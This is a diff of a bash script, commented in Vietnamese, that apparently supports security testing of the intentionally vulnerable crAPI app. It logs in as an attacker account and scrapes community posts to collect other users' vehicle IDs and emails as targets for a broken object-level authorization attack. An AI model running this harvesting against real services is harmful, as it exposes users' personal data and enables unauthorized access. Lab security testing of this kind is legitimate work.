@@ -18,21 +18,26 @@ J="$(crapi_login "$ATTACKER" 'Test1234!')"; trap 'rm -f "$J"' EXIT
 mapfile -t TLS < <(crapi_curl_tls_opts)
 
 # Quét nhiều trang community/posts/recent, gom (vehicleid, email) của NGƯỜI KHÁC.
+# Loại theo XE của kẻ tấn công, không theo email trên bài: community gán sai email tác giả
+# (vd. bài victim13 mang email testuser01) và crapi_bola.sh luân phiên 3 kẻ tấn công, nên
+# xe mang email của testuser01 vẫn là nạn nhân hợp lệ của testuser02/merchant01.
+ATK_VIDS="$(curl -s -A "$BROWSER_UA" "${TLS[@]}" -b "$J" --max-time 20 "$BFF_URL/identity/api/v2/vehicle/vehicles" 2>/dev/null \
+  | grep -oE '[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}' | tr '\n' ' ')"
 OUTJSON="$OUT/seed-verify.json"
 { for off in $(seq 0 30 900); do
     curl -s -A "$BROWSER_UA" "${TLS[@]}" -b "$J" --max-time 20 \
       "$BFF_URL/community/api/v2/community/posts/recent?limit=30&offset=$off"; echo
-  done; } | ATTACKER_EMAIL="$ATTACKER_EMAIL" OUTJSON="$OUTJSON" python3 -c '
+  done; } | ATK_VIDS="$ATK_VIDS" OUTJSON="$OUTJSON" python3 -c '
 import json, sys, os
 seen = {}
-atk = os.environ["ATTACKER_EMAIL"]
+atk = set(os.environ["ATK_VIDS"].split())
 for line in sys.stdin:
     try: d = json.loads(line)
     except Exception: continue
     for p in d.get("posts", []):
         a = p.get("author") or {}
         vid, email = a.get("vehicleid"), a.get("email")
-        if vid and email and email != atk:
+        if vid and email and vid not in atk:
             seen[vid] = email
 owners = set(seen.values())
 print(f"distinct_vehicleids={len(seen)} distinct_owners={len(owners)}")
